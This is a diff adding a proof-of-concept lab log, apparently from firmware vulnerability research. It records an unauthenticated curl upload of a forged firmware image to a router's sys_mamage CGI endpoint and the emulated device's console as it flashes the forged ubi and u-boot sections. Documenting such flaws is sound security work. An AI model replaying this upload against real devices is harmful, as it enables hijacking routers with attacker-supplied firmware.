@@ -1,0 +1,39 @@
+# host: PoC request sent to the emulated device (no cookie / session token)
+#   $ curl -F 'file=@evil_badcrc.ubin;type=application/octet-stream' http://127.0.0.1:49819/cgi-bin/sys_mamage?opcode=5&reset=1
+#   image sha256 518ce77d0af6bd8584398fc4adf7b5232fa73ad15fb2dd3cc554b411c3dab0c4 (32808528 bytes)
+#   < HTTP/1.1 200 OK
+#   < Content-Length: 40
+#   < Server: lighttpd/1.4.55
+#   < {"result":"0","devip":"192.168.188.253"}
+# guest: vendor firmware booted in qemu-system-aarch64 -M virt; serial console (verbatim):
+    LAB:     'macmanage authmac' prints: ERROR
+    LAB:     sysfs secure-boot nodes: sec_auth=absent, qfprom authenticate=absent
+    (... vendor boot output skipped ...)
+    LAB-SYSUPGRADE: vendor /sbin/sysupgrade invoked with: -n /tmp/upgrade_sw.bin
+    (... 7 console lines skipped ...)
+    LAB-FILE: /tmp/upgrade_sw.bin complete: 32808582 bytes md5=dae1a9bff5fa11d7a6a1b916414d99d7
+    (... 2 console lines skipped ...)
+    Sending TERM to remaining processes ... netifd LAB-PS:     1 root      1460 S    /sbin/procd
+    (... 5 console lines skipped ...)
+    Performing system upgrade...
+    (... 1 console lines skipped ...)
+    LAB-FLASH mtd invoked, argv: -e /dev/mtd0 write - /dev/mtd0
+    LAB-FLASH mtd stdin: 573440 bytes, md5=538eaafa1d6a61d693b483d14bcb2ff9
+    (... 1 console lines skipped ...)
+    Flashed sbl1-2249111d25f08aa2014faed6fc66e35e084f6654
+    (... 26 console lines skipped ...)
+    LAB-FLASH mtd invoked, argv: -e /dev/mtd8 write - /dev/mtd8
+    LAB-FLASH mtd stdin: 606208 bytes, md5=b77c2b12deb0c36da5dcb0cafbc35b7e
+    LAB-FLASH vendor mtd exit=1: Could not open mtd device: /dev/mtd8|Can't open device for writing!|
+    Flashed u-boot-5ed2e0a3d5935e809588d1f80dcea2110fe518de
+    (... 1 console lines skipped ...)
+    LAB-FLASH ubiformat invoked, argv: /dev/mtd10 -y -f /tmp/ubi-9fd737028cd79a41a74d3e4ebb2bf64641192641.bin
+    LAB-FLASH ubiformat -f /tmp/ubi-9fd737028cd79a41a74d3e4ebb2bf64641192641.bin: 29622272 bytes, md5=17e1d36bf3e3e45a6c5e82807f1ecc01
+    LAB-FLASH vendor ubiformat exit=255: libmtd: error!: cannot open "/dev/mtd10"|        error 2 (No such file or directory)|libmtd: MTD subsystem is
+    Flashed ubi-9fd737028cd79a41a74d3e4ebb2bf64641192641
+    Upgrade completed
+    Rebooting system...
+    [  150.006589] reboot: Restarting system
+# host: reference digests computed from the uploaded file
+#   forged "ubi" section  (rootfs, data @3184372, 29622272 bytes)            md5 17e1d36bf3e3e45a6c5e82807f1ecc01
+#   forged "u-boot" section (605104 bytes, dd conv=sync pads to 2048)  md5 b77c2b12deb0c36da5dcb0cafbc35b7e
